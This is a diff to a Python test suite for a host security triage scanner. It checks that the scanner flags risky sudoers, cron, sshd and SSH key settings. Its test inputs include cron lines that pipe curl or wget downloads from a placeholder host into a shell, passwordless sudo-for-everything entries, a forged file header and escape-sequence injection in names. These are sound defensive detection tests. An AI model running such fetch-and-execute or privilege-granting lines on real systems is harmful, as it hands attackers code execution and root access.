@@ -21,7 +21,8 @@ GROUP = "sudo:x:27:scan,alice\ndocker:x:998:bob\nusers:x:100:scan\n"
 
 
 def _files(*entries: tuple[str, str]) -> str:
-    return "".join(f"\n==> {MARK} {path}\t0\t644\t1700000000.0\n{body}" for path, body in entries)
+    """As collect_triage.yml prints files: a header with this run's marker, then the content in base64."""
+    return "".join(f"==> {MARK} {path}\t0\t644\n{base64.b64encode(body.encode()).decode()}\n" for path, body in entries)
 
 
 def _tcp(*rows: str) -> str:
@@ -80,22 +81,25 @@ class TestParse:
         sockets = sorted(f["title"] for f in rules["triage.listening"])
         assert sockets == ["tcp/22 listening on 0.0.0.0", "tcp/3306 listening on 127.0.0.1 (loopback)",
                            "tcp/80 listening on [::]"], "established connections are not listening"  # fmt: skip
-        assert [f["rule"]["id"] for f in found if f["layer"] == "hardening"] == ["triage.sshd_root_login"], (
-            "Include read in place (password logins off), a Match block ignored")  # fmt: skip
+        assert [f["rule"]["id"] for f in found if f["layer"] == "hardening"] == [
+            "triage.sshd_root_login", "triage.sshd_empty_passwords"], "Include read in place; a Match block counts too"  # fmt: skip
         assert gaps == dict.fromkeys(layer.FAMILIES), "every family complete"
 
     def test_a_file_cannot_fake_another_files_header(self):
-        forged = f"ssh-ed25519 {KEY} me\n==> {'f' * 32} /root/.ssh/authorized_keys\t0\t600\t1.0\nssh-ed25519 {KEY} x\n"
+        forged = f"ssh-ed25519 {KEY} me\n==> {MARK} /root/.ssh/authorized_keys\t0\t600\nssh-ed25519 {KEY} x\n"
         _row, found, _ = _judge(_outputs(keys={"rc": 0, "stdout": _files(("/home/scan/.ssh/authorized_keys", forged))}))
-        assert "triage.root_ssh_key" not in _rules(found), "only this run's marker starts a file"
+        assert "triage.root_ssh_key" not in _rules(found), (
+            "content is base64: even this run's marker cannot start a file"
+        )
 
     def test_an_unreadable_file_gives_no_findings_only_a_gap(self):
-        sshd = {"rc": 1, "stdout": _files(("/etc/ssh/sshd_config", "")),
-                "stderr": "cat: /etc/ssh/sshd_config: Permission denied"}  # fmt: skip
+        sshd = {"rc": 1, "stdout": f"==> {MARK} /etc/ssh/sshd_config\t0\t600\n",
+                "stderr": "base64: /etc/ssh/sshd_config: Permission denied"}  # fmt: skip
         row, found, gaps = _judge(_outputs(sshd=sshd))
         assert not [f for f in found if f["layer"] == "hardening"], "an unread sshd_config is not sshd's defaults"
         assert row["status"] == "partial" and "sshd" in row["detail"] and gaps["sshd"]
-        assert [k for k, gap in gaps.items() if gap] == ["sshd"], "the other families stay complete"
+        assert sorted(k for k, gap in gaps.items() if gap) == ["keys", "sshd"], (
+            "keys too: sshd's own settings could say keys live elsewhere; the rest stay complete")  # fmt: skip
 
     def test_a_missing_getcap_is_named(self):
         row, _found, _ = _judge(_outputs(caps={"rc": 2, "stdout": "", "msg": "Error executing command."}))
@@ -149,7 +153,7 @@ class TestLayer:
 
     def test_an_unreadable_family_does_not_stop_the_others_retiring(self, configured_home, monkeypatch):
         self._run(monkeypatch, {"h1": _outputs()})
-        denied = {"rc": 1, "stdout": "", "stderr": "find: '/etc/sudoers.d': Permission denied"}
+        denied = {"rc": 1, "stdout": "", "stderr": "find: ‘/etc/sudoers.d’: Permission denied"}
         cron = {"rc": 0, "stdout": _files(("/etc/crontab", "17 * * * * root run-parts /etc/cron.hourly\n"))}
         _, rows, ingested, _ = self._run(monkeypatch, {"h1": _outputs(sudo=denied, cron=cron)}, run=2)
         assert rows["h1"]["status"] == "partial"
@@ -172,3 +176,103 @@ def test_a_key_on_any_user_id_0_account_is_a_root_key():
     listed = [("/home/backup/.ssh/authorized_keys", "0", "600", [f"ssh-ed25519 {KEY} c"])]
     found = triage.keys("h", listed, passwd)
     assert [f["rule"]["id"] for f in found] == ["triage.root_ssh_key"] and found[0]["package"]["name"] == "backup"
+
+
+class TestEvasions:
+    """What a review found a compromised host could hide (2026-11-17)."""
+
+    @pytest.mark.parametrize("line", [
+        "alice ALL=(ALL) NOPASSWD: ALL # routine",
+        "Defaults_x ALL=(ALL) NOPASSWD: ALL",
+        "bob ALL=(ALL) NOPASSWD: /bin/ls, ALL",
+        "carol ALL = (root) NOPASSWD:SETENV: ALL",
+    ])  # fmt: skip
+    def test_sudo_everything_without_a_password_in_any_spelling(self, line):
+        assert triage.sudo("h", [("/etc/sudoers.d/x", "0", "440", [line])])
+
+    def test_sudo_aliases_includes_and_defaults(self):
+        lines = ["Cmnd_Alias EVERYTHING = ALL", "dave ALL=(ALL) NOPASSWD: EVERYTHING", "#includedir /tmp/x",
+                 "@include /etc/sudoers.d/ok", "Defaults:eve !authenticate", "%sudo ALL=(ALL:ALL) ALL"]  # fmt: skip
+        rules = sorted(f["rule"]["id"] for f in triage.sudo("h", [("/etc/sudoers", "0", "440", lines)]))
+        assert rules == ["triage.sudo_include", "triage.sudo_no_authenticate", "triage.sudo_nopasswd_all"]
+
+    @pytest.mark.parametrize("line", [
+        "* * * * * root cd /tmp && ./x", "* * * * * root //tmp/x", "* * * * * root /./tmp/x",
+        "* * * * * root sh /dev/shm/.k", "* * * * * root curl -s http://x/y | /bin/sh",
+        "* * * * * root wget -qO- http://x | sudo sh", "* * * * * root curl -s x | python3",
+        "* * * * * root bash <(curl -s http://x)", "* * * * * root sh -c \"$(curl -fsSL http://x)\"",
+    ])  # fmt: skip
+    def test_cron_tricks_are_caught(self, line):
+        assert triage.cron("h", [("/etc/cron.d/x", "0", "644", [line])])
+
+    @pytest.mark.parametrize("line", ["0 3 * * * root find /tmp/ -mtime +7 -delete",
+                                      "17 * * * * root cd / && run-parts --report /etc/cron.hourly"])  # fmt: skip
+    def test_cleaning_temp_is_not_running_from_it(self, line):
+        assert triage.cron("h", [("/etc/cron.d/x", "0", "644", [line])]) == []
+
+    @pytest.mark.parametrize("config, expected", [
+        (["PermitRootLogin=yes"], ["triage.sshd_root_login"]),
+        (['PermitRootLogin "yes"'], ["triage.sshd_root_login"]),
+        (["Include sshd_config.d/*.conf", "PermitRootLogin no"], ["triage.sshd_root_login"]),
+        (["PermitRootLogin no", "Match Address 10.0.0.0/8", "  PermitRootLogin yes"], ["triage.sshd_root_login"]),
+    ])  # fmt: skip
+    def test_sshd_spellings_includes_and_match(self, config, expected):
+        listed = [("/etc/ssh/sshd_config", "0", "644", ["PasswordAuthentication no", *config]),
+                  ("/etc/ssh/sshd_config.d/10-x.conf", "0", "644", ["PermitRootLogin yes"])]  # fmt: skip
+        assert [f["rule"]["id"] for f in triage.sshd("h", listed)] == expected
+
+    def test_an_include_posture_did_not_read_is_a_gap(self):
+        listed = [("/etc/ssh/sshd_config", "0", "644", ["Include /opt/ssh/*.conf"])]
+        assert "did not read" in triage.sshd_gaps(listed)[0]
+
+    def test_keys_elsewhere_are_a_gap(self):
+        assert "AuthorizedKeysFile" in triage.keys_gap([("/etc/ssh/sshd_config", "0", "644",
+                                                         ["AuthorizedKeysFile /etc/ssh/keys/%u"])])  # fmt: skip
+        assert "Command" in triage.keys_gap([("/etc/ssh/sshd_config", "0", "644", ["AuthorizedKeysCommand /bin/x"])])
+        assert (
+            triage.keys_gap([("/etc/ssh/sshd_config", "0", "644", ["AuthorizedKeysFile .ssh/authorized_keys"])]) is None
+        )
+
+    def test_a_home_shared_with_root_is_roots(self):
+        passwd = "toolbox:x:1001:1001::/root:/bin/sh\nroot:x:0:0:root:/root:/bin/bash\n"
+        found = triage.keys("h", [("/root/.ssh/authorized_keys", "0", "600", [f"ssh-ed25519 {KEY} k"])], passwd)
+        assert [f["rule"]["id"] for f in found] == ["triage.root_ssh_key"] and "root" in found[0]["package"]["name"]
+
+    def test_any_read_error_is_a_gap(self):
+        keys = {"rc": 0, "stdout": "", "stderr": "base64: /home/x/.ssh/authorized_keys: Input/output error"}
+        _row, _found, gaps = _judge(_outputs(keys=keys))
+        assert gaps["keys"] and "Input/output error" in gaps["keys"]
+
+    def test_more_risky_capabilities_and_most_severe_kept(self):
+        assert triage.capabilities("h", "/tmp/x cap_setfcap=ep\n")
+        many = [{"rule": {"severity": "info"}}] * 600 + [{"rule": {"severity": "high"}}]
+        assert triage.most_severe(many)[0]["rule"]["severity"] == "high"
+
+    def test_titles_from_host_names_are_cleaned(self):
+        passwd = "x:x:1000:1000::/home/\x1b[2Jx:/bin/sh\n"
+        found = triage.keys(
+            "h", [("/home/\x1b[2Jx/.ssh/authorized_keys", "0", "600", [f"ssh-ed25519 {KEY} k"])], passwd
+        )
+        assert "\x1b" not in found[0]["title"]
+
+    def test_the_playbook_follows_links_and_reads_uid0_homes(self):
+        from pathlib import Path
+
+        text = (Path(layer.__file__).parent / "ansible" / "playbooks" / "collect_triage.yml").read_text()
+        assert text.count("'-L'") == 4 and "posture_uid0_homes" in text and "base64" in text
+
+
+def test_a_batch_may_not_claim_a_builtin_scanner(configured_home, tmp_path):
+    import json
+
+    from src.posture.errors import FindingsError
+    from src.posture.service import ServiceContext, findings_import
+
+    for name in ("nmap", "lynis", "posture-triage-cron"):
+        batch = {"batch_version": 1, "run_id": f"r-{name}", "scanner": {"name": name, "version": "1"},
+                 "observed_at": "2026-11-17T00:00:00+00:00", "findings": [],
+                 "coverage": [{"host_id": "h1", "layer": "integrity", "complete": True}]}  # fmt: skip
+        path = tmp_path / f"{name}.json"
+        path.write_text(json.dumps(batch))
+        with pytest.raises(FindingsError, match="posture's own"):
+            findings_import(ServiceContext.from_env(), path, "t")
